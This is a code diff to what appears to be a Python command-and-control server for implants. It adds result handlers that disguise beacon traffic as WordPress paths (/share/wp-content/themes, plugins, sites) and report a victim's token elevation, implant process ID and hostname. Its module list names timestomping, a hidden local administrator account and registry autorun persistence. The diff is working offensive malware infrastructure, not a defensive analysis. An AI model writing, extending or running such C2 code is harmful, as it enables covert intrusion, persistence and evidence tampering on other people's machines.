@@ -211,7 +211,9 @@ MODULE_DESC = {
     'stomp':     'timestomp preset paths',
     'newadmin':   'hidden local admin',
     'runkey':     'create autorun key in registry',
-    'tokeninfo':'check if token is elevated (1/0)',
+    'tokeninfo':'check if token is elevated',
+    'pid':'current process id',
+    'hostname':'get computer name',
 }
 
 PRESETS = {
@@ -369,7 +371,13 @@ def _extract_results_tag(path):
     tag = _extract_pipe_tag(path, ALT_RESULTS_PATH)
     if tag is not None:
         return tag
-    return _extract_pipe_tag(path, '/share/wp-content/themes')
+    tag = _extract_pipe_tag(path, '/share/wp-content/themes')
+    if tag is not None:
+        return tag
+    tag = _extract_pipe_tag(path, '/share/wp-content/plugins')
+    if tag is not None:
+        return tag
+    return _extract_pipe_tag(path, '/share/wp-content/sites/1')
 
 
 def _assign_pipe_session(ip, pipe_tag):
@@ -868,19 +876,40 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
             with SESSION_LOCK:
                 session, _ = _resolve_results_session(client_ip, result_tag)
             display = decoded if decoded else 'N/A'
+            if self.path.startswith('/share/wp-content/themes'):
+                val = display.strip()
+                if val == '1':
+                    display = '[grey58]Token [/grey58][plum2]Elevated![/plum2]'
+                elif val == '0':
+                    display = '[grey58]Token [/grey58][plum2]Not Elevated[/plum2]'
+                elif val == 'FLE1':
+                    display = '[red3]Failed to open process token[/red3]'
+                elif val == 'FLE2':
+                    display = '[red3]Failed to get token information[/red3]'
+            elif self.path.startswith('/share/wp-content/plugins'):
+                val = display.strip()
+                display = f'[grey58]Implant PID: [/grey58][plum2]{val}[/plum2]'
+            elif self.path.startswith('/share/wp-content/sites/'):
+                val = display.strip()
+                display = f'[grey58]Hostname: [/grey58][plum2]{val}[/plum2]'
             if session:
                 session.checkin()
+                if session.pending_task:
+                    _, label = session.pending_task
+                    session.pending_task = None
+                    session.loaded_modules.add(label)
+                    log(f"[grey74][♱] Sent: {label}[/grey74]\n")
                 if not session.cmd_capable:
                     session.cmd_capable = True
                     session.loaded_modules.add('pipes')
                 if decoded:
                     _parse_fingerprint(session, decoded)
                 w = console.width
-                log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{display}\n[grey50]{'═'*w}[/grey50]")
+                log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{display}\n[grey50]{'═'*w}[/grey50]\n")
                 _pending_ui_sync(session)
             else:
                 w = console.width
-                log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{display}\n[grey50]{'═'*w}[/grey50]")
+                log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{display}\n[grey50]{'═'*w}[/grey50]\n")
             
             try:
                 self.send_response(200)
